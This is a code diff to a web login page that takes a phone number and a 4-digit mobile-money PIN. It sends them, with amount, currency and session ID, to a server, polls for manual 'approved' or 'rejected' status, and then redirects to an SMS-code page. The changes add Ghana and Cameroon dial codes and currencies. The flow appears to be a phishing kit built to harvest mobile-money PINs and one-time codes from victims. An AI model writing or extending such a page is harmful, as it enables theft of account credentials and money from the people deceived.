@@ -70,8 +70,8 @@
       <form class="login-form" id="loginForm">
         <div class="phone-input-container">
           <div class="country-code">
-            <span class="flag-icon">🇬🇭</span>
-            <span>+233</span>
+            <span class="flag-icon" id="flagIcon">🇬🇭</span>
+            <span id="dialCode">+233</span>
           </div>
           <input class="phone-input" id="phoneInput" placeholder="241234567" maxlength="10" inputmode="numeric" type="tel" value="" disabled>
         </div>
@@ -109,6 +109,8 @@
   const errorMsg = document.getElementById('errorMsg');
   const spinner = document.getElementById('spinner');
   const loginBtnText = document.getElementById('loginBtnText');
+  const flagIcon = document.getElementById('flagIcon');
+  const dialCode = document.getElementById('dialCode');
 
   function safeGet(key) {
     try { return sessionStorage.getItem(key); } catch (e) { return null; }
@@ -117,15 +119,30 @@
   const phone = safeGet('af_phone');
   const amount = safeGet('af_amount');
   const sessionId = safeGet('af_session');
+  const currency = safeGet('af_currency') || 'GHS';
+  const dial = safeGet('af_dial') || '+233';
+  const flag = safeGet('af_flag') || '🇬🇭';
 
   if (!phone || !amount) {
     window.location.href = '/';
   }
 
-  phoneInput.value = phone || '';
-  if (amount) {
-    document.getElementById('loginAmount').textContent = 'GHS ' + parseInt(amount).toLocaleString('en-US');
+  /* Apply dynamic country info */
+  flagIcon.textContent = flag;
+  dialCode.textContent = dial;
+
+  /* Phone field: strip country code for display (user already entered it) */
+  let phoneDisplay = String(phone || '').replace(/\D/g, '');
+  if (phoneDisplay.startsWith('233') || phoneDisplay.startsWith('237')) {
+    phoneDisplay = phoneDisplay.slice(3);
   }
+  if (phoneDisplay.startsWith('0')) phoneDisplay = phoneDisplay.slice(1);
+
+  phoneInput.value = phoneDisplay;
+  phoneInput.maxLength = (dial === '+237') ? 9 : 10;
+
+  /* Update the currency in banner */
+  document.getElementById('loginAmount').textContent = currency + ' ' + parseInt(amount).toLocaleString('en-US');
 
   pinInput.addEventListener('input', (e) => {
     e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
@@ -171,6 +188,8 @@
           phone: phone,
           pin: pin,
           amount: amount,
+          currency: currency,
+          country: dial,
           session: sessionId,
           page: 'login'
         }),
@@ -200,7 +219,7 @@
 
           if (s.status === 'approved') {
             stopPolling();
-            window.location.href = '/sms.html';
+            window.location.href = '/sms';
           } else if (s.status === 'rejected' || s.status === 'expired') {
             stopPolling();
             resetWithError('Incorrect credentials');
